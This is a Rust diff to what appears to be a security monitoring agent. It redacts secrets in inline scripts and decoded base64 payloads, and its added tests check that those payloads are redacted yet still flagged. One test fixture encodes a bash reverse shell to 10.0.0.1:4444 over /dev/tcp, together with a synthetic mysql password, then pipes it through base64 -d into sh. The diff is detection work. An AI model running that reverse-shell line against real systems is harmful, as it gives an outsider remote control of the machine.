@@ -234,6 +234,24 @@ pub fn interpreter_context(comm: &str, exe: &str, cmdline: &str) -> Option<Inter
     let inline_script = inline_script_arg(cmdline);
     let decoded_payloads = decode_base64_blobs(cmdline);
     let indicators = script_indicators(cmdline, &inline_script, &decoded_payloads);
+    // Indicators are taken from the clear text above; what is kept and shipped
+    // is redacted (TRAPD-Agent#403). The command line itself already is.
+    // Shell syntax only for shells: in Python, Perl, Ruby, Node … a
+    // `--password=x` inside a string literal is no option.
+    let shell = matches!(lang, "bash" | "sh" | "zsh");
+    let redact = |s: String| {
+        let clean = if shell {
+            trapd_schema::redact_unix::script(&s)
+        } else {
+            trapd_schema::redact_unix::source(&s)
+        };
+        match clean {
+            std::borrow::Cow::Owned(clean) => clean,
+            std::borrow::Cow::Borrowed(_) => s,
+        }
+    };
+    let inline_script = inline_script.map(redact);
+    let decoded_payloads: Vec<String> = decoded_payloads.into_iter().map(redact).collect();
 
     // Only emit when we actually learned something beyond "this is an interpreter".
     if inline_script.is_none() && decoded_payloads.is_empty() && indicators.is_empty() {
@@ -665,6 +683,39 @@ mod tests {
         .unwrap();
         assert_eq!(i.lang, "bash");
         assert!(i.indicators.contains(&"reverse_shell".to_string()));
+    }
+
+    #[test]
+    fn non_shell_inline_code_keeps_option_like_literals() {
+        let cmdline = "python3 -c print('--password=example'); open('https://app:Syn7hetic@h/')";
+        let i = interpreter_context("python3", "/usr/bin/python3", cmdline).unwrap();
+        let script = i.inline_script.unwrap();
+        assert!(script.contains("--password=example"), "{script}");
+        assert!(!script.contains("Syn7hetic"), "{script}");
+    }
+
+    #[test]
+    fn decoded_payloads_are_kept_redacted_but_still_flagged() {
+        // Synthetic placeholder value only (TRAPD-Agent#403).
+        use base64::Engine as _;
+        let payload =
+            "mysql -uroot -pSyn7hetic db -e 'select 1'; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1";
+        let b64 = base64::engine::general_purpose::STANDARD.encode(payload);
+        let cmdline = format!("bash -c echo {b64} | base64 -d | sh");
+        let i = interpreter_context("bash", "/bin/bash", &cmdline).unwrap();
+        assert!(
+            i.indicators.contains(&"reverse_shell".to_string()),
+            "{:?}",
+            i.indicators
+        );
+        assert!(!i.decoded_payloads.is_empty());
+        for p in &i.decoded_payloads {
+            assert!(!p.contains("Syn7hetic"), "{p}");
+        }
+        assert!(i
+            .decoded_payloads
+            .iter()
+            .any(|p| p.contains("-p***redacted***")));
     }
 
     #[test]
